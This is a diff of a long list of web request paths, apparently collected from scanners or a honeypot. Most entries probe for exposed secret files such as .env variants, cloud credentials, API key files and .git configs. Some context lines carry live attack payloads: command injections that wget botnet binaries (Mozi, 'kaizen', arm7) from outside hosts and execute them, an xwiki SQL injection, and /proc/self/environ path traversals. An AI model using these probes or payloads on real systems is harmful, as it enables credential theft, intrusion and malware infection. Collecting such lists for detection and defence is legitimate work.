@@ -54,8 +54,8 @@ html/.env
 prod/.env
 storage/logs/laravel.log
 storage/.env
-sitemap.xml
 api/.git/config
+sitemap.xml
 config.php.bak
 database.sql
 env
@@ -63,14 +63,14 @@ settings.py
 backup.sql
 database.yml
 dump.sql
-mcp/
 site.zip
-sse
 .svn/entries
 application.yml
 appsettings.json
 client/.env
+mcp/
 old/.env
+sse
 .env.orig
 db.sql
 settings/.env
@@ -83,27 +83,27 @@ package.json
 v1/.env
 htdocs/.env
 .env.php
-developmentserver/metadatauploader
 package-lock.json
+developmentserver/metadatauploader
 terraform.tfstate
 yarn.lock
-api/mcp
 dashboard/.env
 debug.log
 web.config
-*
+api/mcp
 application.properties
 application/.env
 backup/.env
 secrets.yml
 sendgrid.env
 staging/.env
+*
 .env.local.php
 config.env
 error.log
 geoserver/web/
-login
 shop/.env
+login
 settings.json
 info
 portal/.env
@@ -144,7 +144,6 @@ test
 ?phpinfo=-1
 ?url=.env
 API/.env
-aaa9
 apis/.env
 app_dev.php/_profiler/.env
 assets/.env
@@ -160,6 +159,7 @@ system/.env
 test/.env.php
 twilio/.env.php
 var/.env.local.php
+aaa9
 auth/.env
 configuration.json
 store/.env
@@ -492,6 +492,7 @@ webpages/login.html
 .env_backup
 .github/workflows/deploy.yml
 .pypirc
+ReportServer
 _layouts/15/error.aspx
 config.yml
 docker/compose/withMongo/.env
@@ -514,7 +515,6 @@ wsman
 .env.bak~
 .env.old~
 .env.temp
-ReportServer
 adminer.php
 app.js
 audio/.env
@@ -1310,6 +1310,7 @@ api/v1/pods
 api/v3/meta
 app
 app.js.map
+app/.env.backup
 app/.terraform/terraform.tfstate
 app/amplify.yaml
 app/amplify.yml
@@ -1522,6 +1523,7 @@ project/.env.local
 project/.env.production
 project/.env.staging
 pub/.env
+public/.env.test
 public/config.json
 qa/.env
 qa/.env.local
@@ -1774,6 +1776,7 @@ agora/.env
 amplifyconfiguration.json
 ansible/vault.yml
 api-docs/
+api/.env.docker
 api/actuator/env
 api/graphql
 api/hyper.Index/config
@@ -1792,7 +1795,6 @@ app-order-client/.env
 app.config
 app.zip
 app/.aws/credentials
-app/.env.backup
 app/.env.live
 app/.env.preprod
 app/.env.qa
@@ -2124,7 +2126,6 @@ public/.env.live
 public/.env.preprod
 public/.env.qa
 public/.env.swp
-public/.env.test
 public/.env.uat
 public/config.js
 readme.html
@@ -3241,7 +3242,6 @@ api/.env.bk
 api/.env.ci
 api/.env.db
 api/.env.development.local
-api/.env.docker
 api/.env.jpg
 api/.env.override
 api/.env.private
@@ -6191,11 +6191,18 @@ zmusic-frontend/.env
 .env%20
 .env%23
 .env%3F
+.env-release.log
+.env-server.conf
+.env-server.log
+.env-service.env
+.env-test-suite
+.env-user-config
 .env../
 .env..;/
 .env.0
 .env.1.bak
 .env.2.bak
+.env.2024.backup
 .env.?v=18e62112069df05c
 .env.admin
 .env.ai?v=18e6211209f3cfd9
@@ -6234,6 +6241,7 @@ zmusic-frontend/.env
 .env.mongo
 .env.mysql
 .env.nexmo
+.env.node.local
 .env.oauth
 .env.old?v=18e62112f7fca607
 .env.openai
@@ -6241,6 +6249,7 @@ zmusic-frontend/.env
 .env.orig?v=18e6211207f20cd5
 .env.paypal
 .env.preview
+.env.private.key
 .env.prod?v=18e6211232b28683
 .env.prod?v=18e6211249597af6
 .env.production.bak?v=18e6211ee070cd7a
@@ -6251,6 +6260,7 @@ zmusic-frontend/.env
 .env.qa?v=18e62112378f47c7
 .env.queue
 .env.redis
+.env.runtime.dev
 .env.saml
 .env.sample?v=18e62112107f442c
 .env.save?v=18e62112fe7d9df9
@@ -6550,6 +6560,7 @@ _next/image
 _next/rsc
 _nodes
 _phpinfo.php?v=18e6211228dca4a1
+_production/.env
 _profiler/empty/search/results?limit=10
 _profiler/open
 _profiler/open?file=app/config/parameters.yml
@@ -6559,6 +6570,7 @@ _profiler/phpinfo?v=18e621122df9f3e6
 _redis
 _rsc
 _search
+_staff/php/.env
 _watcher/_query/watches
 _wdt
 _wdt/
@@ -6568,7 +6580,9 @@ a/../.env?v=18e621121a389e0f
 a/../.git/config?v=18e62112c0f71e6e
 a3a3b438cfad40b6bfc954603cded90a
 a3y932v00lutyl
+academy2019/.env
 accounting/control/main
+acellemail/.env
 actions/users/login
 actions/users/session-info
 actuator/configprops?v=18e62110fa1fb697
@@ -6587,6 +6601,7 @@ admin.jsa
 admin.pl
 admin.shtml
 admin/%252eenv
+admin/.env.stage
 admin/.env?v=18e62111a4e619d9
 admin/.env_example
 admin/.env_old
@@ -6623,6 +6638,7 @@ ai21/.env?v=18e621122e791233
 altair
 amplify/.config/local-aws-info.json
 analysis.ipynb?v=18e6211e7305f98d
+android_app/.env
 angular.zip
 ansible.zip
 ansible/group_vars/all.yml
@@ -6641,13 +6657,20 @@ anthropic/key.txt?v=18e62111788c8b2d
 anthropic/keys.json?v=18e621117d4b8b7f
 anthropic/secrets.json?v=18e621117d30f179
 anthropic/settings.json?v=18e621116088b2f7
+apde.edu.gt/.env
 api-docs%252ejson
 api-docs.json
 api-docs?v=18e6211c9703a6df
 api.tar.gz
 api.zip
+api/.django.env
+api/.env-example
+api/.env-sample
+api/.env.config
 api/.env.local?v=18e6211f623a021f
 api/.env.production?v=18e6211f634827d5
+api/.env.project
+api/.env.travis
 api/.env?v=18e6211251773c7e
 api/.envrc
 api/2.0/mlflow/experiments/list
@@ -6729,6 +6752,17 @@ api/v3/.env
 api/v4/ci/variables
 api/w/admins/jobs_u/get_log_file/../../../../proc/self/environ
 api/w/starter/jobs_u/get_log_file/../../../../proc/self/environ
+api:80/.env.dist
+api:80/.env.old
+api:80/.env.prod
+api:80/.env.save
+api:80/api/.env
+api:80/app/.env
+api:80/apps/.env
+api:80/back/.env
+api:80/cms/.env
+api:80/core/.env
+api:80/rest/.env
 api_key.txt
 apikey.txt
 apis/config/config.js?v=18e62110ce34b574
@@ -6813,6 +6847,7 @@ auth/.env?v=Xq4xJ
 auth/signin
 auth/v1/health
 authpoint/
+autoupgrade/.env
 awcuser/cgi-bin/vcs?xml=noXsl
 awcuser/cgi-bin/vcs?xml=withXsl&xsl=/vcs/vcs_home.xsl
 aws-bedrock/.env?v=18e6211057fe0396
@@ -6854,6 +6889,7 @@ backup.tar?v=18e6211ca859123f
 backup.zip.bak?v=18e6211c5140165f
 backup.zip?v=18e6211cab1d25c9
 backup/%2eenv?v=uWddx
+backup/.env.prod
 backup/.env?v=18e6211ee36f4c0c
 backup/.env?v=uWddx
 backup/.git/
@@ -6868,10 +6904,14 @@ backup_2021.zip
 backup_2022.zip
 backup_2023.zip
 backup_2024.zip
+backups/.env.bak
+backups/.env.old
 backups/.env?v=18e6211ee36474af
 backups/db.sql.gz
 backups/site.tar.gz?v=ugpvm
+bak/.env.staging
 bak/phpinfo.php
+bak/private/.env
 bank/.env
 base.asp
 base.aspx
@@ -6884,9 +6924,16 @@ base.jsp
 base.php
 base.pl
 base.shtml
+bdi.talenta/.env
 bedrock/.env?v=18e62111981a33dd
 bedrock/config.json?v=18e6211059e7c251
 bedrock/credentials?v=18e621105b89b6ce
+beta/.env-sample
+beta/.env.backup
+beta/.env.config
+beta/.env.docker
+beta/.env.sample
+beta/.env.travis
 bins/bin.arm7
 bins/bin.m68k
 bins/bin.mips
@@ -6906,6 +6953,7 @@ build../.env
 build.tar.gz
 build.zip
 build/%2eenv?v=13EMu
+build/.env.local
 build/manifest.json
 buwhudk5a5dzxh
 c/
@@ -7023,6 +7071,7 @@ config/master.key.bak
 config/master.key?v=18e621109215e079
 config/minimax.json?v=18e621109af81c80
 config/mistral.json?v=18e621108c1586af
+config/old/.env
 config/openai.config.js?v=18e62110de2c8808
 config/openai.json?v=18e62110f423d67d
 config/openai.json?v=18e621139ac14417
@@ -7059,6 +7108,8 @@ config/vertex.json?v=18e62110e24f387e
 config/voyage.json?v=18e6211062865aa0
 config_dump
 configs.zip
+configs/.env.bak
+configs/prod.env
 configs/routes-4aug.js?v=18e6211cafa18ef4
 configs/routes.js?v=18e6211cac583d45
 configuration%2ephp%2ebak?v=RS1O6
@@ -7070,6 +7121,7 @@ console/dashboard/executorCount?zkClusterKey=1%27-extractvalue(1,concat(0x0a,ver
 constants.php
 constants.py?v=18e6211f8446c2b3
 consul/config.json
+consulation/.env
 contact-us/
 contact/
 contactus/
@@ -7081,6 +7133,7 @@ controller/admin/post.js?v=18e6211c833a927a
 controller/api/post.js?v=18e6211c9ba78e56
 controllers/settings.js?v=18e6211c9461fd05
 controlpanel
+core/.env.local
 core/.env?v=18e62111b26a6232
 core/.env?v=jyDte
 core/auth/login/
@@ -7104,6 +7157,7 @@ crm/.env?v=Pd0uR
 cron/.env?v=18e621124fe7eb4d
 ctrlt/DeviceUpgrade_1
 cugc066buj57v6
+curso-styde/.env
 customer/account/create/
 customer/account/login/
 cve202615748/
@@ -7156,6 +7210,7 @@ design/assets/js/util.js/.env
 desktop/.env
 dev.zip
 dev/.env?v=18e621125214986f
+dev_zarrel/.env
 development.yml
 development.zip
 development/.env?v=18e62111ad3564f8
@@ -7164,7 +7219,10 @@ device.rsp?opt=___S_O_S_T_R_E_A_MAX___&mdb=sos&mdc=wget+http%3A%2F%2F94.26.106.2
 device.rsp?opt=sys&cmd=___S_O_S_T_R_E_A_MAX___&mdb=sos&mdc=cd%20%2Ftmp%3Brm%20arm7%3B%20wget%20http%3A%2F%2F45.198.224.89%2Farm7%3B%20chmod%20777%20%2A%3B%20.%2Farm7%20dvr
 disclaimer.php/.env
 dist.tar.gz
+dist/.env.local
+dist/config/.env
 django.tar.gz
+django_app/.env
 dknp3y2yhmw5ux
 dl/dlzc/yd/ini
 dns-query?dns=MkcBAAABAAAAAAAAA2RvaAhvdmVyc2VhcwMxNzIDMjMzAzE2NQMxMzkIMjAyNjExMTIEdGVzdAl3aGl0ZWNodW4Ec2hvcAAAAQAB
@@ -7178,6 +7236,7 @@ docker/.env?v=18e62112789f358c
 docker/app/.env?v=18e6211279ef5584
 dockerfiles/sample.env
 docs.zip
+docs/.env.local
 docs/openapi.json?v=18e6211cbcccffe4
 docs/swagger.json
 documentation/.env
@@ -7198,6 +7257,8 @@ dump/.env
 dump/backup.zip
 dw8J
 e50on8epc2fcr6
+e_detector/.env
+ecc/laravel/.env
 elasticsearch/_cluster/health
 elevenlabs/.env?v=18e621124bed3032
 elision-dialer/agent/astguiclient.php
@@ -7219,7 +7280,9 @@ error/
 es/_cluster/health
 eshccklq8l0hpe
 etc/.env?v=18e6211f56d690ca
+etc/project/.env
 events/.env
+experts-api/.env
 export/backup.zip
 export/db.sql.gz
 exports/.env
@@ -7258,6 +7321,7 @@ fucpms8rb50ywr
 functions/.env?v=18e6211f7dd860d6
 functions/v1/
 g8er3c5osyyx5t
+game_engine/.env
 gateway/.env
 gatsby-config.js?v=18e621111dab78c1
 gb6mlorz6ohbq2
@@ -7286,6 +7350,7 @@ gql
 graphql-playground
 graphql/console
 graphql?query=%7B__schema%7BqueryType%7Bname%7D%7D%7D
+greenshaded/.env
 groq/.env?v=18e62112720df3c9
 hall/api/hyper.Index/config
 haloocom_connect4/astguiclient.php
@@ -7316,6 +7381,7 @@ horizon/dashboard
 host-info%2ephp?v=3RY2I
 host.php
 host.php?v=5XLMo
+housingbook/.env
 html.zip
 html.zip?v=18e6211c4f1d64c4
 html/.git/
@@ -7418,6 +7484,7 @@ keys.env
 keys.json?v=18e6211eff74a5ef
 keys.txt
 keys.zip
+khabir/app/.env
 kmonbaseqt078133c7
 kmonbaseqt2d96db6a
 kmonbaseqt533563d7
@@ -7449,11 +7516,17 @@ kube/config
 kubernetes/deployment.yaml?v=18e6211fa1dbba83
 kubernetes/secrets.yml
 kva4pspfnz1wp1
+kyc/.env-example
+kyc/.env.example
+kyc/.env.project
+kyc/.env.travis
 kyc/.env?v=18e62111a3fcfdc6
 lambda/.env?v=18e6211f7dcdfb73
 lara/info.php?v=18e6211ccc7d897d
 lara/phpinfo.php?v=18e6211ccc93abfd
 laradock/docker-compose.yml
+laramailer/.env
+larasocial/.env
 laravel.tar.gz
 laravel.zip
 laravel/.env?v=18e6211277a709e7
@@ -7496,6 +7569,7 @@ localstart.shtml
 log-viewer/logs
 log.tar.gz
 log/app.log?v=18e6211e01dbad22
+log_visitor/.env
 login.cgi?cli=aa%20aa%27;cd%20/tmp;wget%20-q%20http://127.0.0.1/a3f8d2/kaizen.mips%20-O%20.k%26%26chmod%20777%20.k%26%26./.k%20selfrep.dlink%26%26exit;wget%20-q%20http://127.0.0.1/a3f8d2/kaizen.mpsl%20-O%20.k%26%26chmod%20777%20.k%26%26./.k%20selfrep.dlink%26%26exit;wget%20-q%20http://127.0.0.1/a3f8d2/kaizen.arm7%20-O%20.k%26%26chmod%20777%20.k%26%26./.k%20selfrep.dlink%26%26exit;wget%20-q%20http://127.0.0.1/a3f8d2/kaizen.arm%20-O%20.k%26%26chmod%20777%20.k%26%26./.k%20selfrep.dlink%27$
 login/%252eenv
 login/requireLogin
@@ -7506,6 +7580,7 @@ logs/debug.log?v=18e6211e31aba6c5
 logs/env
 logs/error.log?v=18e6211e32cb5d44
 logs/laravel.log?v=18e6211e2ff04ac6
+lrp-backend/.env
 lshw?osVer=a&osCode=b&osKernel=c&agentVersion=e&serial=f
 m0m1oxxbpc9dul
 mPlayer
@@ -7621,6 +7696,7 @@ nobmjdpnfmvoid
 node.zip
 node/.env_example?v=18e6211cd7678580
 node/1.json
+node/config/.env
 node_modules/.env?v=18e62112617703ad
 nodejs.zip
 nomad/secrets.json
@@ -7663,11 +7739,13 @@ odinhttpcall1796551903
 odinhttpcall1796901970
 odinhttpcall1796905809
 odinhttpcall1796945809
+old/.env.example
 old/.git/
 old/.git/HEAD
 old/.git/config
 old/.git/reconx-6284c93a732e
 old/backup.zip
+olesistemas/.env
 op/7_md/9/1/2/3/4
 open/tcp//https//
 openai-config.json?v=18e62110c4c27ae1
@@ -7766,6 +7844,8 @@ private.key?v=18e6211037cac8df
 private.pem?v=18e621103f5eba68
 private.txt
 private/%2eenv?v=kEPo7
+private/.env.bak
+private/.env.dev
 private/.env?v=18e6211f43a15324
 pro/%252eenv
 pro/%2eenv?v=ryzSQ
@@ -7773,6 +7853,12 @@ proc/%2eenv?v=y1AIY
 processor/%2eenv?v=1My9s
 prod-api/basesetting/officeDocument/ingore/getHallSetting?name=real_name_place_order&p=wxmini
 prod.zip
+prod/.env-sample
+prod/.env.backup
+prod/.env.config
+prod/.env.docker
+prod/.env.sample
+prod/.env.travis
 prod/.env?v=18e62111a59e41d2
 production.json
 production.sql
@@ -7794,6 +7880,7 @@ public/js/config.js
 public/js/main.js?v=18e6211124fc5227
 public/wp-config.php
 public_html.zip?v=18e6211c4f78a560
+public_site/.env
 pulse
 push/%252eenv
 pyproject.toml?v=18e6211e24dd3aba
@@ -7802,6 +7889,7 @@ q7y5rgnaiw4ase
 qmduuu5r8kx482
 qo6r1am4xibw3y
 qoog5jn1chz7m0
+qsgtl58k9ezbb3
 query?q=SHOW+DIAGNOSTICS
 queues/.env
 quote/
@@ -7837,6 +7925,7 @@ rest/about/version.json?v=18e6211cc82234bd
 rest/config
 rest/v1/
 rest/wikis/xwiki/query?q=where%20doc.name=length(%27a%27)*org.apache.logging.log4j.util.Chars.SPACE%20or%201%3C%3E%271%5C%27%27%20union%20select%201,2,3,sleep(7)%20%23%27&type=hql&distinct=0
+revisao/cms/.env
 rightside/agent/astguiclient.php
 routes/.env?v=x2qH0
 rpc/soap-axis/confluenceservice-v1?wsdl
@@ -7862,6 +7951,7 @@ salesforce/.env
 sanctum/csrf-cookie
 sapi/debug/default/view
 scheduler/.env
+scholarship/.env
 script
 scripts.zip
 scripts/.env?v=18e6211f6f86857d
@@ -7886,12 +7976,16 @@ secrets.yml?v=18e62110843f307a
 secrets/%2eenv?v=ymR4P
 secrets/.env?v=18e6211fbfda72a4
 secrets/vault.json
+secure/.env.test
 secured/phpinfo.php?v=18e6211235e44c04
 security/%2eenv?v=2a8Sb
 security/.env?v=2a8Sb
 seed.txt
 seed/.env
 sendgrid.json
+sendgrid/en/.env
+sendgrid/v1/.env
+sendgrid/v2/.env
 server-info
 server-info%252ephp
 server-info%2ephp?v=cWlUS
@@ -7961,6 +8055,7 @@ shell?cd+/tmp;rm_DEFANGED+*;wget+http://127.0.0.1:41886/Mozi.a;chmod+777+Mozi.a;
 shell?cd+/tmp;rm_DEFANGED+*;wget+http://127.0.0.1:45884/Mozi.a;chmod+777+Mozi.a;/tmp/Mozi.a+jaws
 shell?cd+/tmp;rm_DEFANGED+*;wget+http://127.0.0.1:51758/Mozi.a;chmod+777+Mozi.a;/tmp/Mozi.a+jaws
 shell?cd+/tmp;wget+-q+http://127.0.0.1/a3f8d2/kaizen.mips+-O+.k&&chmod+777+.k&&./.k+selfrep.jaws&&exit;wget+-q+http://127.0.0.1/a3f8d2/kaizen.mpsl+-O+.k&&chmod+777+.k&&./.k+selfrep.jaws&&exit;wget+-q+http://127.0.0.1/a3f8d2/kaizen.arm7+-O+.k&&chmod+777+.k&&./.k+selfrep.jaws&&exit;wget+-q+http://127.0.0.1/a3f8d2/kaizen.arm+-O+.k&&chmod+777+.k&&./.k+selfrep.jaws
+sic-laravel/.env
 site-backup.zip?v=18e6211c4ee12c48
 site.zip?v=18e6211c5dadc151
 site/.env?v=18e6211266a83631
@@ -7976,6 +8071,7 @@ sites/default/settings.local.php
 sito/wp-includes/wlwmanifest.xml
 sms.py?v=18e62111c50cfaba
 smtp.php
+smtp/.cache/.env
 smtp/config.php
 soap.cgi?service=WANIPConn1
 social.env
@@ -7985,6 +8081,7 @@ source.tar.gz
 source/%2eenv?v=6dGBP
 sources.zip
 soy-un-test-1793109733
+spreadsheet/.env
 spring.zip
 sql/backup.sql.gz
 sra_%7BBA195980-CD49-458b-9E23-C84EE0ADCD75%7D/
@@ -7993,6 +8090,7 @@ src/anthropic.ts?v=18e621113165dd81
 src/api/config.js
 src/config.php
 src/config.py?v=18e6211fb63b24a3
+src/env/.env.dev
 src/main/resources/application-prod.yml
 src/main/resources/application.properties?v=18e6211fe4932bfd
 src/main/resources/application.yml
